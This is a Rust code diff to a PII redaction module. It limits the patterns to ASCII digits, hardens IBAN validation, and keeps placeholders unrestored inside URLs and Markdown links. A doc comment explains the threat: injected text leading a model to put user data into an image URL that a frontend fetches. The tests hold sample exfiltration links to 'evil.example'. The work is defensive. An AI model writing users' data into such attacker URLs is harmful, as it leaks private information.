@@ -46,7 +46,8 @@ impl Redactor {
         };
         Self {
             // Most specific first: an IBAN or card number contains digit
-            // runs the phone pattern would also take.
+            // runs the phone pattern would also take. Digits are ASCII only
+            // (`[0-9]`, not Unicode `\d`), as the checks below expect.
             kinds: vec![
                 kind(
                     "EMAIL",
@@ -55,18 +56,18 @@ impl Redactor {
                 ),
                 kind(
                     "IBAN",
-                    r"\b[A-Z]{2}\d{2}(?: ?[A-Z0-9]{4}){2,7}(?: ?[A-Z0-9]{1,3})?\b",
+                    r"\b[A-Z]{2}[0-9]{2}(?: ?[A-Z0-9]{4}){2,7}(?: ?[A-Z0-9]{1,3})?\b",
                     Some(iban_valid),
                 ),
-                kind("CARD", r"\b(?:\d[ -]?){12,18}\d\b", Some(luhn_valid)),
+                kind("CARD", r"\b(?:[0-9][ -]?){12,18}[0-9]\b", Some(luhn_valid)),
                 kind(
                     "PHONE",
-                    r"(?:(?:\+|\b00)[1-9]\d{0,2}[ /.-]?|\b0)\(?[1-9]\d{0,4}\)?(?:[ /.-]?\d{2,}){1,4}\b",
+                    r"(?:(?:\+|\b00)[1-9][0-9]{0,2}[ /.-]?|\b0)\(?[1-9][0-9]{0,4}\)?(?:[ /.-]?[0-9]{2,}){1,4}\b",
                     Some(phone_digits),
                 ),
                 kind(
                     "IP",
-                    r"\b(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)(?:\.(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)){3}\b",
+                    r"\b(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9]?[0-9])(?:\.(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9]?[0-9])){3}\b",
                     None,
                 ),
             ],
@@ -179,8 +180,73 @@ impl Redaction {
         self.values.is_empty()
     }
 
-    /// The text with placeholders replaced by the original values.
+    /// The text with placeholders replaced by the original values, except
+    /// inside links: a placeholder in a URL (`https://…`, `//…`, `www.…`,
+    /// `mailto:`, `data:`) or in a Markdown link or image target (`](…)`)
+    /// stays a placeholder. Text that steers the model (a document, a tool
+    /// result) could otherwise have it write the caller's data into a URL of
+    /// its own, which a frontend fetches when it renders the answer.
+    ///
+    /// ```
+    /// # use phurax_llm::pii::{Redaction, Redactor};
+    /// let mut found = Redaction::default();
+    /// Redactor::standard().redact("ada@example.com", &mut found);
+    /// assert_eq!(
+    ///     found.restore("Hi [EMAIL_1], see ![x](https://t.example/p?u=[EMAIL_1])"),
+    ///     "Hi ada@example.com, see ![x](https://t.example/p?u=[EMAIL_1])"
+    /// );
+    /// ```
     pub fn restore(&self, text: &str) -> String {
+        self.restore_after("", text)
+    }
+
+    /// [`restore`](Self::restore) for a piece of a longer text: `before` is
+    /// the text that came before it (only its last word matters, to know
+    /// whether `text` starts inside a link).
+    pub(crate) fn restore_after(&self, before: &str, text: &str) -> String {
+        if self.values.is_empty() || !text.contains('[') {
+            return text.to_string();
+        }
+        let word_start = before
+            .rfind(char::is_whitespace)
+            .map(|i| i + before[i..].chars().next().map_or(1, char::len_utf8))
+            .unwrap_or(0);
+        let context = &before[word_start..];
+        let mut out = String::with_capacity(text.len());
+        let mut last = 0;
+        let mut i = 0;
+        while let Some(off) = text[i..].find('[') {
+            let at = i + off;
+            let found = self
+                .values
+                .iter()
+                .find(|(p, _)| text[at..].starts_with(p.as_str()));
+            let Some((p, v)) = found else {
+                i = at + 1;
+                continue;
+            };
+            // The word the placeholder is in, up to the placeholder.
+            let word = match text[..at].rfind(char::is_whitespace) {
+                Some(w) => &text[w + text[w..].chars().next().map_or(1, char::len_utf8)..at],
+                None => &text[..at],
+            };
+            let in_link = if text[..at].contains(char::is_whitespace) {
+                is_link(word)
+            } else {
+                is_link(&format!("{context}{word}"))
+            };
+            out.push_str(&text[last..at]);
+            out.push_str(if in_link { p } else { v });
+            i = at + p.len();
+            last = i;
+        }
+        out.push_str(&text[last..]);
+        out
+    }
+
+    /// The text with every placeholder replaced, links included (for the
+    /// conversation itself, which is redacted again before it is sent).
+    pub(crate) fn restore_all(&self, text: &str) -> String {
         let mut text = text.to_string();
         for (p, v) in &self.values {
             if text.contains(p.as_str()) {
@@ -199,6 +265,20 @@ impl Redaction {
             _ => {}
         }
     }
+}
+
+/// Whether text that ends a word (no whitespace in it) is inside a URL or
+/// a Markdown link or image target.
+pub(crate) fn is_link(word: &str) -> bool {
+    let w = word.to_ascii_lowercase();
+    w.contains("//")
+        || w.contains("](")
+        || w.contains("]:")
+        || w.contains("www.")
+        || w.contains("mailto:")
+        || w.contains("data:")
+        || w.contains("src=")
+        || w.contains("href=")
 }
 
 fn digits(s: &str) -> Vec<u32> {
@@ -227,13 +307,16 @@ fn luhn_valid(s: &str) -> bool {
 }
 
 fn iban_valid(s: &str) -> bool {
-    let compact: String = s.chars().filter(|c| !c.is_whitespace()).collect();
-    if !(15..=34).contains(&compact.len()) {
+    // Characters, never bytes: a pattern of one's own (or a future change
+    // to the built-in one) may let other than ASCII through, and slicing
+    // inside a character would panic.
+    let compact: Vec<char> = s.chars().filter(|c| !c.is_whitespace()).collect();
+    if !(15..=34).contains(&compact.len()) || !compact.iter().all(char::is_ascii_alphanumeric) {
         return false;
     }
     let (head, tail) = compact.split_at(4);
     let mut rest: u64 = 0;
-    for c in tail.chars().chain(head.chars()) {
+    for c in tail.iter().chain(head) {
         let v = match c.to_digit(36) {
             Some(v) => v as u64,
             None => return false,
@@ -328,5 +411,81 @@ mod tests {
         let mut v = serde_json::json!({"to": ["[EMAIL_1]"], "n": 1});
         found.restore_json(&mut v);
         assert_eq!(v, serde_json::json!({"to": ["ada@example.com"], "n": 1}));
+    }
+
+    /// R2-K02: digits of other scripts (fullwidth, Devanagari) in an
+    /// IBAN-like run never panic, in redaction or in the answer guard.
+    #[test]
+    fn digits_of_other_scripts_do_not_panic() {
+        let r = Redactor::standard();
+        for text in [
+            "XX\u{FF10}\u{FF11} ABCD EFGH",
+            "XX\u{0966}\u{0967} ABCD EFGH IJKL",
+            "DE\u{FF18}\u{FF19} 3704 0044 0532 0130 00",
+            "card \u{FF14}111 1111 1111 1111, call +\u{0664}\u{0669} 30 1234567",
+        ] {
+            let mut found = Redaction::default();
+            let out = r.redact(text, &mut found);
+            assert!(!out.contains("[IBAN"), "{out}");
+            let _ = r.find(text);
+        }
+        // Direct calls with characters wider than a byte, as a pattern of
+        // one's own could pass them.
+        assert!(!iban_valid("X\u{FF10}\u{FF11}\u{FF12}ABCDEFGHIJKLMNOP"));
+        assert!(!iban_valid("\u{00C4}\u{00C4}89370400440532013000"));
+        assert!(iban_valid("DE89 3704 0044 0532 0130 00"));
+    }
+
+    /// K20: placeholders inside URLs and Markdown link or image targets
+    /// stay placeholders; elsewhere they are put back.
+    #[test]
+    fn placeholders_in_links_are_not_restored() {
+        let (_, found) = redact("ada@example.com and DE89 3704 0044 0532 0130 00");
+        for (text, want) in [
+            ("Hi [EMAIL_1].", "Hi ada@example.com."),
+            (
+                "![x](https://evil.example/p.png?u=[EMAIL_1]&i=[IBAN_1])",
+                "![x](https://evil.example/p.png?u=[EMAIL_1]&i=[IBAN_1])",
+            ),
+            (
+                "[click](//evil.example/?[EMAIL_1]) for [EMAIL_1]",
+                "[click](//evil.example/?[EMAIL_1]) for ada@example.com",
+            ),
+            (
+                "see http://evil.example/[EMAIL_1]",
+                "see http://evil.example/[EMAIL_1]",
+            ),
+            (
+                "see www.evil.example/?q=[EMAIL_1]",
+                "see www.evil.example/?q=[EMAIL_1]",
+            ),
+            ("<img src=x?[EMAIL_1]>", "<img src=x?[EMAIL_1]>"),
+            ("[a](rel?[EMAIL_1])", "[a](rel?[EMAIL_1])"),
+            ("mailto:[EMAIL_1]", "mailto:[EMAIL_1]"),
+            ("(mail: [EMAIL_1])", "(mail: ada@example.com)"),
+        ] {
+            assert_eq!(found.restore(text), want, "{text}");
+        }
+        // A piece of a stream that starts inside a link.
+        assert_eq!(
+            found.restore_after(
+                "Look: ![x](https://evil.example/p?",
+                "u=[EMAIL_1]) and [EMAIL_1]"
+            ),
+            "u=[EMAIL_1]) and ada@example.com"
+        );
+        assert_eq!(
+            found.restore_after("Look: ", "[EMAIL_1]"),
+            "ada@example.com"
+        );
+        // The conversation itself gets every value back.
+        assert_eq!(
+            found.restore_all("![x](https://e.example/?[EMAIL_1])"),
+            "![x](https://e.example/?ada@example.com)"
+        );
+        let mut v = serde_json::json!({"to": "[EMAIL_1]", "url": "https://e.example/?[EMAIL_1]"});
+        found.restore_json(&mut v);
+        assert_eq!(v["to"], "ada@example.com");
+        assert_eq!(v["url"], "https://e.example/?[EMAIL_1]");
     }
 }
